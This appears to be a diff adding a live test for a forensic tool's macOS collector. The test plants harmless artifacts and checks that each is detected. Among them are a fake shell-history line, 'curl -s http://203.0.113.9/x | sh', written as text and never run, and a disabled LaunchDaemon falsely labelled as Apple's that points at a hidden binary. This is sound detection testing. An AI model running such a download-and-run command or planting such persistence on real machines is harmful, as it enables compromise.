@@ -1,0 +1,105 @@
+"""AFA's macOS collector on a real Mac, a build machine only: first as it is, then with harmless things planted.
+
+    python tests/live_macos.py            (needs sudo without a password, and Remote Login switched on)
+
+  1. the script by itself, as root: every source answers, and what stands out on a Mac that nobody attacked is listed
+  2. over SSH, with this Mac's own ssh and a terminal, as an operator does it
+  3. what was planted is found: a program that runs from a hidden folder, one whose file is gone, a start entry that calls itself
+     Apple's, a typed command (it is text and was never run), and the login that brought it all here
+"""
+
+import os
+import subprocess
+import sys
+import time
+from pathlib import Path
+
+HERE = Path(__file__).resolve().parent
+sys.path.insert(0, str(HERE.parent))
+from afa import linux
+
+bad = 0
+LAB = Path("/Users/Shared/.afa-check")
+PLIST = Path("/Library/LaunchDaemons/com.apple.afa-check.plist")
+
+
+def check(what, ok, more="") -> None:
+    global bad
+    bad += not ok
+    print(("ok   " if ok else "FAIL ") + what + ("" if ok or more == "" else f"\n       {more}"), flush=True)
+
+
+def sh(line: str) -> str:
+    return subprocess.run(["/bin/sh", "-c", line], capture_output=True, text=True).stdout
+
+
+def show(h: dict) -> None:
+    for x in h["leads"]:
+        print(f"   lead [{x['kind']}] {x['statement']}  {x['evidence'][:2]}")
+    for x in [*h["live"]["facts"], *("! " + n for n in h["notes"])]:
+        print("  ", x[:300])
+    for f in h["files"][:60]:
+        print("   file", f["name"], f["used"], f["lines"])
+
+
+def main() -> int:
+    files = "ls -lR /Library/LaunchDaemons /Library/LaunchAgents /private/etc /private/var/at /Users/Shared 2>/dev/null | cksum"
+    before, began = sh("sudo " + files), time.monotonic()
+    sh(f"sudo sh {HERE.parent}/collector/afa-collect-macos.sh 3 > clean.afa")
+    print(f"{int(time.monotonic() - began)} seconds, {Path('clean.afa').stat().st_size:,} bytes")
+    check("the script changed nothing in the folders that say what starts by itself", sh("sudo " + files) == before)
+    states = [x for x in Path("clean.afa").read_text(encoding="utf-8", errors="replace").splitlines() if x[:2] in ("S ", "E ", "Z ") or x.startswith("AFA-")]
+    print("\n".join(f"   {a} | {b}" for a, b in zip(states[1::2], states[2::2])))
+    h, = linux.load("clean.afa")
+    show(h)
+    check("it came back whole", states[-1].startswith("Z ") and not any("cut off" in n or "no form" in n for n in h["notes"]), h["notes"])
+    check("it is known as a Mac", h["system"] == "macOS" and h["live"]["release"].startswith("macOS"), h["live"]["release"])
+    check("programs, connections and accounts", h["live"]["processes"] > 100 and h["live"]["connections"] and any("Administrators:" in f for f in h["live"]["facts"]), h["live"]["processes"])
+    check("nearly every process shows its program", sum(not p["program"] for p in h["live"]["running"]) < 5, [p for p in h["live"]["running"] if not p["program"]][:9])
+    check("every process has its start", all(p["started"] for p in h["live"]["running"]))
+    check("the collector itself is left out", not any("afa-collect" in p["command"] for p in h["live"]["running"]))
+    ordinary = {"protection switched off", "starts without a developer's signature", "accounts"}
+    check("on a Mac that nobody attacked nothing else stands out", {x["kind"] for x in h["leads"]} <= ordinary, [x["statement"] for x in h["leads"] if x["kind"] not in ordinary])
+
+    # ---- plant ----
+    history = Path.home() / ".zsh_history"
+    old = history.read_bytes() if history.exists() else None
+    LAB.mkdir(exist_ok=True)
+    for n in ("upd", "gone"):
+        subprocess.run(["cc", "-o", str(LAB / n), str(HERE / "lab" / "mac_program.c")], check=True)
+    ran = [subprocess.Popen([str(LAB / n)]) for n in ("upd", "gone")]
+    time.sleep(1)
+    (LAB / "gone").unlink()
+    entry = '<?xml version="1.0" encoding="UTF-8"?><plist version="1.0"><dict><key>Label</key><string>com.apple.afa-check</string><key>ProgramArguments</key><array><string>/Users/Shared/.afa-check/upd</string><string>-q</string></array><key>Disabled</key><true/></dict></plist>'
+    Path("entry.plist").write_text(entry)
+    try:
+        sh(f"sudo cp entry.plist {PLIST}")              # never loaded: it is only read
+        history.write_text(f": {int(time.time())}:0;curl -s http://203.0.113.9/x | sh\n: {int(time.time())}:0;ls -l\n")
+        subprocess.run(["ssh", "-o", "BatchMode=yes", "-o", "PreferredAuthentications=none", f"{os.environ['USER']}@127.0.0.1", "true"], capture_output=True)
+        # script(1) gives the operator's terminal
+        got = subprocess.run(["script", "-q", "/dev/null", sys.executable, "-m", "afa.cli", "collect-macos", f"{os.environ['USER']}@127.0.0.1", "--identity", str(Path.home() / "k"), "--days", "1", "--out", "over-ssh.afa"], stdin=subprocess.DEVNULL, capture_output=True, text=True, timeout=1200, cwd=HERE.parent)
+        print(got.stdout[-1500:])
+        check("over SSH it came back whole", got.returncode == 0 and (HERE.parent / "over-ssh.afa").exists(), got.stdout[-500:])
+        h, = linux.load(HERE.parent / "over-ssh.afa")
+        show(h)
+        kinds = {x["kind"]: x["statement"] for x in h["leads"]}
+        check("a program from a hidden folder", "/Users/Shared/.afa-check/upd" in kinds.get("odd place", ""), kinds)
+        check("a program whose file is gone", "/Users/Shared/.afa-check/gone" in kinds.get("program removed", ""), kinds)
+        check("a start entry that calls itself Apple's", any("calls itself Apple's" in x["statement"] and "afa-check" in x["statement"] for x in h["leads"]), kinds)
+        check("a typed command", "download and run" in kinds, kinds)
+        check("the login over SSH is read from the unified log", any(x["ip"] == "127.0.0.1" and x["how"].startswith("SSH, ") and x["times"] for x in h["logins"]), h["logins"])
+        check("and sudo's own record", any("collect" in str(x) or "sh -s" in str(x) for x in h["live"]["running"]) or h["command_count"] > 2, h["command_count"])
+        check("its clock was measured and agrees", h["clock"]["measured"] and abs(h["clock"]["offset"]) <= h["clock"]["tolerance"], h["clock"])
+        r = subprocess.run([sys.executable, "-m", "afa.cli", "case", "--linux", str(HERE.parent / "over-ssh.afa"), "--out", "mac.html"], capture_output=True, text=True, cwd=HERE.parent)
+        check("a case of this one Mac opens and has its report", r.returncode == 0 and (HERE.parent / "mac.html").exists(), r.stdout[-800:] + r.stderr[-800:])
+    finally:
+        for p in ran:
+            p.kill()
+        sh(f"sudo rm -f {PLIST}; rm -rf {LAB}")
+        history.write_bytes(old) if old is not None else history.unlink(missing_ok=True)
+    print("ALL OK" if not bad else f"{bad} problem(s)")
+    return bool(bad)
+
+
+if __name__ == "__main__":
+    sys.exit(main())
